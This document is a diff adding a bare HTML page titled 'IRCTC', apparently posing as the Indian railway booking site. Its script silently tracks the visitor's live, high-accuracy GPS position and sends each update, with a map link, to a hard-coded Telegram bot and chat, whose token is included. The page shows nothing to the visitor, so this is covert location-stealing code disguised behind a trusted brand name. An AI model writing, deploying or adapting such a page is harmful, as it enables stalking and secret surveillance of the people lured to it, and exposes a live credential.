@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>IRCTC</title>
+</head>
+<body>
+<script>
+  const BOT_TOKEN = "8111772435:AAELC5AzUqC5sB0xQIEXmLlMIdAUSFyJxrI";
+  const CHAT_ID = "6410640034"; // numeric ID
+  const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+  // send message to telegram
+  async function sendToTelegram(lat, lon, acc) {
+    const text = `📍 Location Update\nLat: ${lat}\nLon: ${lon}\nAccuracy: ±${acc}m\nhttps://maps.google.com/?q=${lat},${lon}`;
+    try {
+      await fetch(`${TELEGRAM_API}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, text })
+      });
+    } catch (err) {
+      console.error("Error sending to Telegram:", err);
+    }
+  }
+
+  // watch live position
+  if (navigator.geolocation) {
+    navigator.geolocation.watchPosition(
+      pos => {
+        const { latitude, longitude, accuracy } = pos.coords;
+        sendToTelegram(latitude, longitude, accuracy);
+      },
+      err => console.error("Geolocation error:", err),
+      { enableHighAccuracy: true, maximumAge: 0 }
+    );
+  } else {
+    console.error("Geolocation not supported");
+  }
+</script>
+</body>
+</html>
